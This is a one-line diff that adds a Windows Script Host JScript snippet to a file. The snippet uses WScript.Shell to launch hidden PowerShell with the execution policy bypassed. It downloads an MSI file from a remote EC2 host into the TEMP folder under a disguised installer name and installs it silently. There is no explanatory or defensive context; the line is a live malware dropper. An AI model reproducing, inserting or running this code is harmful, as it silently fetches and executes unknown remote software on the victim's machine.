@@ -1,0 +1,1 @@
+var w=new ActiveXObject("WScript.Shell");w.Run('powershell -w Hidden -ep Bypass -c "iwr http://ec2-18-117-134-206.us-east-2.compute.amazonaws.com/w -OutFile $env:TEMP\\\\em_fcn5nvLc_installer_Win7-Win11_x86_x64.msi;cmd /c $env:TEMP\\\\em_fcn5nvLc_installer_Win7-Win11_x86_x64.msi /quiet"',0,false);
